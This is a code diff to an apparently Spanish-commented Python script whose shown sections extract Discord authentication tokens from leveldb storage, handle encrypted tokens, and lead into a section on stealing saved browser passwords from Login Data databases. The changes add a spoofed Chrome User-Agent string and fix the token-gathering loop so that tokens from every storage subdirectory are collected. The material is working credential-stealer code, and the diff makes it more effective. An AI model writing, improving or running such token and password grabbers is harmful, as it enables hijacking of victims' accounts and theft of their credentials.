@@ -14,6 +14,13 @@ import sqlite3
 import urllib.request
 
 
+USER_AGENT = (
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) "
+    "AppleWebKit/537.36 (KHTML, like Gecko) "
+    "Chrome/126.0.0.0 Safari/537.36"
+)
+
+
 # ── Ejemplo 1: Extraccion de tokens RAW (leveldb) ─────────────
 
 def example_raw_tokens() -> list[str]:
@@ -83,14 +90,14 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
     print(f"  encrypted_key prefix: {encrypted_key[:10]}...")
     print(f"  encrypted_key length: {len(encrypted_key)}")
 
+    raw_tokens: list[str] = []
+    encrypted_tokens: list[str] = []
+
     # Leer tokens del leveldb
     for subdir in ("Local Storage", "Network"):
         leveldb_dir = os.path.join(discord_path, subdir, "leveldb")
         if not os.path.isdir(leveldb_dir):
             continue
-
-        raw_tokens = []
-        encrypted_tokens = []
 
         for filename in os.listdir(leveldb_dir):
             if not (filename.endswith(".log") or filename.endswith(".ldb")):
@@ -111,9 +118,7 @@ def example_encrypted_tokens() -> dict[str, list[str]]:
                 else:
                     raw_tokens.append(token)
 
-        return {"raw": list(set(raw_tokens)), "encrypted": list(set(encrypted_tokens))}
-
-    return {"raw": [], "encrypted": []}
+    return {"raw": list(set(raw_tokens)), "encrypted": list(set(encrypted_tokens))}
 
 
 # ── Ejemplo 3: Contraseñas de navegadores (Login Data SQLite) ──
